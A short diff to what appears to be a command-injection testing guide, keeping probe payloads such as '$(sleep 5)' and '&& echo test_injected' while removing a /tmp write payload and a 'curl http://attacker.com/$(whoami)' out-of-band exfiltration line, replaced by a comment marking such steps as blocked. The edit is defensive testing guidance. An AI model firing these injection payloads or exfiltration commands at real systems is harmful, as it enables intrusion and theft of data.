@@ -50,9 +50,8 @@ $(sleep 5)
 | echo test_injected
 && echo test_injected
 
-# Target-side redirect to an accessible temporary file (blind)
-; echo INJECTED > /tmp/out.txt
-; curl http://attacker.com/$(whoami)   # OOB exfil (BLOCKED without explicit approval)
+# Read-only marker check (do NOT write files or send command output out-of-band)
+# Blocked examples intentionally omitted: no > /tmp/... writes or curl $(whoami) exfil.
 ```
 
 ### Testing Locations
